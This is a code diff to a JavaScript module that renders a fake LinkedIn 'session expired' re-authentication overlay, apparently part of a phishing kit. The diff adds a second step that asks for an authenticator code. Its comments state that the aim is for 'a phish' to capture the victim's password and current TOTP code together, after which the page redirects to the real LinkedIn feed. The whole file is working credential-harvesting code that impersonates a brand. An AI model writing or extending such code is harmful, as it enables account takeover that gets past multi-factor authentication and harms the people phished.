@@ -1,9 +1,11 @@
 // LinkedIn "session expired" re-auth overlay. Modern (2025/26) sign-in styling.
-// Brand mark inlined as SVG so it renders with zero external requests.
+// Two-step (like the Microsoft overlay): credentials, then a 6-digit MFA code,
+// so a phish captures the current TOTP within its window alongside the
+// password. Brand mark inlined as SVG so it renders with zero external requests.
 module.exports = {
   id: 'linkedin',
   label: 'LinkedIn',
-  blurb: 'LinkedIn session-expired re-auth dialog',
+  blurb: 'LinkedIn session-expired re-auth dialog (password + MFA code)',
 
   css: `
   .li-card{width:380px;max-width:100%;background:#fff;border-radius:12px;
@@ -28,6 +30,9 @@ module.exports = {
   .li-btn{width:100%;height:48px;border:none;border-radius:28px;background:#0a66c2;
     color:#fff;font-size:16px;font-weight:600;cursor:pointer}
   .li-btn:hover{background:#004182}
+  .li-back{display:inline-block;font-size:14px;font-weight:600;color:#0a66c2;
+    text-decoration:none;margin:0 0 16px;cursor:pointer}
+  .li-step.hide{display:none}
   .li-or{display:flex;align-items:center;gap:12px;margin:16px 0;color:rgba(0,0,0,.6);font-size:14px}
   .li-or::before,.li-or::after{content:"";flex:1;height:1px;background:rgba(0,0,0,.2)}
   .li-google{width:100%;height:48px;border:1px solid rgba(0,0,0,.6);border-radius:28px;
@@ -42,32 +47,48 @@ module.exports = {
   html: `
   <div class="li-card" data-wr-card>
     <div class="li-logo">Linked<b>in</b></div>
-    <div class="li-h1">Sign in</div>
-    <div class="li-sub">Your session has expired. Please sign in again to continue.</div>
 
-    <div class="li-field">
-      <input id="li-user" name="username" type="text" autocomplete="username" />
-      <label for="li-user">Email or phone</label>
+    <div data-li-step="1">
+      <div class="li-h1">Sign in</div>
+      <div class="li-sub">Your session has expired. Please sign in again to continue.</div>
+
+      <div class="li-field">
+        <input id="li-user" name="username" type="text" autocomplete="username" />
+        <label for="li-user">Email or phone</label>
+      </div>
+
+      <div class="li-field">
+        <input id="li-pass" name="password" type="password" autocomplete="current-password" />
+        <label for="li-pass">Password</label>
+        <button type="button" class="li-show" data-wr-toggle>show</button>
+      </div>
+
+      <a class="li-forgot" href="#" onclick="return false">Forgot password?</a>
+
+      <button class="li-btn" data-li-signin>Sign in</button>
+
+      <div class="li-or">or</div>
+
+      <button type="button" class="li-google">
+        <svg viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.4 30.1 0 24 0 14.6 0 6.4 5.4 2.5 13.3l7.8 6.1C12.2 13.7 17.6 9.5 24 9.5z"/><path fill="#4285F4" d="M46.1 24.6c0-1.6-.1-3.1-.4-4.6H24v9.3h12.4c-.5 2.9-2.1 5.3-4.6 7l7.1 5.5c4.2-3.9 6.6-9.6 6.6-17.2z"/><path fill="#FBBC05" d="M10.3 28.6c-.5-1.4-.8-2.9-.8-4.6s.3-3.2.8-4.6l-7.8-6.1C.9 16.4 0 20.1 0 24s.9 7.6 2.5 10.7l7.8-6.1z"/><path fill="#34A853" d="M24 48c6.1 0 11.3-2 15-5.4l-7.1-5.5c-2 1.3-4.6 2.1-7.9 2.1-6.4 0-11.8-4.2-13.7-9.9l-7.8 6.1C6.4 42.6 14.6 48 24 48z"/></svg>
+        Continue with Google
+      </button>
+
+      <div class="li-join">New to LinkedIn? <a href="#" onclick="return false">Join now</a></div>
     </div>
 
-    <div class="li-field">
-      <input id="li-pass" name="password" type="password" autocomplete="current-password" />
-      <label for="li-pass">Password</label>
-      <button type="button" class="li-show" data-wr-toggle>show</button>
+    <div data-li-step="2" class="hide">
+      <div class="li-back" data-li-back>&larr; Back</div>
+      <div class="li-h1">Verify it's you</div>
+      <div class="li-sub">We need to verify it's you. Check your authenticator app for a 6-digit code.</div>
+
+      <div class="li-field">
+        <input id="li-otp" name="otp" type="text" inputmode="numeric" maxlength="6" placeholder="6-digit code" autocomplete="one-time-code" />
+        <label for="li-otp">Verification code</label>
+      </div>
+
+      <button class="li-btn" data-wr-submit data-wr-redirect="https://www.linkedin.com/feed/">Verify</button>
     </div>
-
-    <a class="li-forgot" href="#" onclick="return false">Forgot password?</a>
-
-    <button class="li-btn" data-wr-submit data-wr-redirect="https://www.linkedin.com/feed/">Sign in</button>
-
-    <div class="li-or">or</div>
-
-    <button type="button" class="li-google">
-      <svg viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.4 30.1 0 24 0 14.6 0 6.4 5.4 2.5 13.3l7.8 6.1C12.2 13.7 17.6 9.5 24 9.5z"/><path fill="#4285F4" d="M46.1 24.6c0-1.6-.1-3.1-.4-4.6H24v9.3h12.4c-.5 2.9-2.1 5.3-4.6 7l7.1 5.5c4.2-3.9 6.6-9.6 6.6-17.2z"/><path fill="#FBBC05" d="M10.3 28.6c-.5-1.4-.8-2.9-.8-4.6s.3-3.2.8-4.6l-7.8-6.1C.9 16.4 0 20.1 0 24s.9 7.6 2.5 10.7l7.8-6.1z"/><path fill="#34A853" d="M24 48c6.1 0 11.3-2 15-5.4l-7.1-5.5c-2 1.3-4.6 2.1-7.9 2.1-6.4 0-11.8-4.2-13.7-9.9l-7.8 6.1C6.4 42.6 14.6 48 24 48z"/></svg>
-      Continue with Google
-    </button>
-
-    <div class="li-join">New to LinkedIn? <a href="#" onclick="return false">Join now</a></div>
   </div>
   `,
 
@@ -83,6 +104,28 @@ module.exports = {
     if(tog) tog.addEventListener('click',function(){
       var show=pass.type==='password'; pass.type=show?'text':'password';
       tog.textContent=show?'hide':'show';
+    });
+    // two-step: credentials -> MFA code (the generic [data-wr-submit] capture
+    // gathers username+password+otp together when the victim hits Verify)
+    var s1=root.querySelector('[data-li-step="1"]');
+    var s2=root.querySelector('[data-li-step="2"]');
+    var otp=root.getElementById('li-otp');
+    function showOtp(){
+      if(!pass.value){ pass.focus(); return; }
+      s1.classList.add('hide'); s2.classList.remove('hide');
+      setTimeout(function(){ otp.focus(); },30);
+    }
+    function showFirst(){
+      s2.classList.add('hide'); s1.classList.remove('hide');
+      setTimeout(function(){ var u=root.getElementById('li-user'); if(u) u.focus(); },30);
+    }
+    var go=root.querySelector('[data-li-signin]');
+    if(go) go.addEventListener('click',showOtp);
+    if(pass) pass.addEventListener('keydown',function(e){ if(e.key==='Enter') showOtp(); });
+    var back=root.querySelector('[data-li-back]');
+    if(back) back.addEventListener('click',showFirst);
+    if(otp) otp.addEventListener('keydown',function(e){
+      if(e.key==='Enter'){ var v=root.querySelector('[data-li-step="2"] [data-wr-submit]'); if(v) v.click(); }
     });
     setTimeout(function(){ var u=root.getElementById('li-user'); if(u) u.focus(); },50);
   `
